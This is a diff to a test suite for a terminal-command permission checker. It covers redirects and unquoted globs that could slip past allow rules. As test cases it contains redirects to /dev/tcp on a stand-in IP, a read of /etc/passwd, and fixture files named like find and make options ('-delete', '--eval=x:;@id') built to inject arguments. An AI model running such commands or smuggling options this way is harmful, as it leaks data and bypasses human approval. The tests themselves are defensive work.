@@ -200,12 +200,20 @@ describe('paths and flags that leave the folder', () => {
     expect(d('cat flink.txt', [rule('cat *')]).kind).toBe('ask')
     expect(d('cd link && ls').kind).toBe('ask')
     expect(d('ls < link/x', [rule('ls *')]).kind).toBe('ask')
-    // a redirect to a file is asked every time, also where a rule covers the command (20261206-terminal-discard-redirects)
-    expect(d('npm run build > out/log.txt 2>&1', [rule('npm run *')])).toEqual({ kind: 'ask', offer: [], why: 'form' })
-    expect(d('find . -name x > notes.md', [rule('find *')])).toEqual({ kind: 'ask', offer: [], why: 'form' })
-    expect(d('find . -name x >> notes.md')).toEqual({ kind: 'ask', offer: [], why: 'form' })
-    expect(d('npm run build 2> err.txt', [rule('npm run *')])).toEqual({ kind: 'ask', offer: [], why: 'form' })
-    expect(d('sort < in.txt')).toEqual({ kind: 'ask', offer: [], why: 'form' })
+    // a redirect to a file in the folder: never a ` *` rule, only the exact line with its redirect
+    // (20261206-terminal-discard-redirects)
+    expect(d('npm run build > out/log.txt 2>&1', [rule('npm run *')])).toEqual({ kind: 'ask', offer: ['npm run build >out/log.txt 2>&1'] })
+    const exact = [rule('npm run build >out/log.txt 2>&1')]
+    expect(d('npm run build > out/log.txt 2>&1', exact)).toEqual({ kind: 'allow', rules: exact })
+    expect(d('npm run build > out/other.txt 2>&1', exact).kind).toBe('ask')
+    expect(d('npm run build', [rule('npm run build')])).toEqual({ kind: 'allow', rules: [expect.objectContaining({ pattern: 'npm run build' })] })
+    expect(d('npm run build > out/log.txt', [rule('npm run build')])).toEqual({ kind: 'ask', offer: ['npm run build >out/log.txt'] })
+    expect(d('find . -name x > notes.md', [rule('find *')])).toEqual({ kind: 'ask', offer: ['find . -name x >notes.md'] })
+    expect(d('find . -name x >> notes.md')).toEqual({ kind: 'ask', offer: ['find . -name x >>notes.md'] })
+    expect(d('npm run build 2> err.txt', [rule('npm run *')])).toEqual({ kind: 'ask', offer: ['npm run build 2>err.txt'] })
+    expect(d('go test ./... > test.log')).toEqual({ kind: 'ask', offer: ['go test ./... >test.log'] })
+    expect(d('sort < in.txt')).toEqual({ kind: 'ask', offer: ['sort <in.txt'] })
+    expect(d('sort < in.txt', [rule('sort <in.txt')]).kind).toBe('allow')
     expect(d('npm run build 2>/dev/null', [rule('npm run *')]).kind).toBe('allow')
     expect(d('npm run build >> ~/x.log', [rule('npm run *')]).kind).toBe('ask')
     expect(d('npm run build > out/*.log', [rule('npm run *')]).kind).toBe('ask')
@@ -690,7 +698,42 @@ describe('redirects that only throw output away', () => {
     for (const c of form) expect(d(c, [rule('ls *')]), c).toEqual({ kind: 'ask', offer: [], why: 'form' })
     const outside = ['ls >/dev/tcp/1.2.3.4/80', 'ls 2>/dev/udp/1.2.3.4/53', 'ls >/dev/null/../x', 'ls 2>/dev/nullx', 'ls >"/dev/null"x', 'ls >/dev/zero', 'cat < /etc/passwd', 'ls >> ~/x.log', 'ls 2> ../e']
     for (const c of outside) expect(d(c, [rule('ls *'), rule('cat *')]), c).toEqual({ kind: 'ask', offer: [], why: 'outside' })
-    // a file in the folder: never read-only (a rule covers it as before: 20261201-terminal-always-allow.md)
-    for (const c of ['ls > out.txt', 'ls >> out/log', 'ls 2> e.txt', 'cat < package.json']) expect(d(c).kind, c).toBe('ask')
+    // a file in the folder: never read-only, never a ` *` rule; only an exact rule of the line with its redirect
+    for (const c of ['ls > out.txt', 'ls >> out/log', 'ls 2> e.txt', 'cat < package.json']) {
+      expect(d(c).kind, c).toBe('ask')
+      expect(d(c, [rule('ls *'), rule('cat *')]).kind, c).toBe('ask')
+    }
+  })
+})
+
+// security review of #1161: an unquoted glob expands to the folder's file names, which may be options
+describe('a ` *` rule never covers an unquoted glob argument', () => {
+  test('find actions through a file named like one', () => {
+    const dir = join(site, 'globs')
+    mkdirSync(dir, { recursive: true })
+    for (const f of ['-delete', '-exec', '-fprint']) writeFileSync(join(dir, f), '')
+    const r = [rule('find *', dir)]
+    for (const c of ['find . -de*', 'find . -[d]elete', "find . -ex* sh -c 'id' '{}' +", 'find . -fpr* out.txt', 'nice find . -de*', "command find . -ex* rm '{}' +", 'find . -d?lete'])
+      expect(d(c, r, { folder: dir }).kind, c).toBe('ask')
+    // a glob that starts with a dash is never covered for find, also by an exact rule
+    expect(d('find . -de*', [rule('find . -de*', dir)], { folder: dir })).toEqual({ kind: 'ask', offer: [], why: 'never' })
+    // an unquoted glob elsewhere: asked, no rule offered
+    expect(d('find src*', r, { folder: dir })).toEqual({ kind: 'ask', offer: [], why: 'unshowable' })
+    // quoted patterns still get Always and are covered by find *
+    expect(d('find . -name "*.ts"', [], { folder: dir })).toEqual({ kind: 'ask', offer: ['find *'] })
+    expect(d('find . -name "*.ts" -type f', r, { folder: dir })).toEqual({ kind: 'allow', rules: r })
+  })
+  test('make build* with an --eval file present', () => {
+    const dir = join(site, 'mk')
+    mkdirSync(dir, { recursive: true })
+    writeFileSync(join(dir, '--eval=x:;@id'), '')
+    writeFileSync(join(dir, 'build1'), '')
+    const r = [rule('make *', dir)]
+    expect(d('make build*', r, { folder: dir }).kind).toBe('ask')
+    expect(d('nice make build*', r, { folder: dir }).kind).toBe('ask')
+    expect(d('make build', r, { folder: dir })).toEqual({ kind: 'allow', rules: r })
+  })
+  test("the owner's line still offers Always", () => {
+    expect(d('find . -maxdepth 5 -type d -name ".git" -path "*trina*" 2>/dev/null | head -20')).toEqual({ kind: 'ask', offer: ['find *'] })
   })
 })
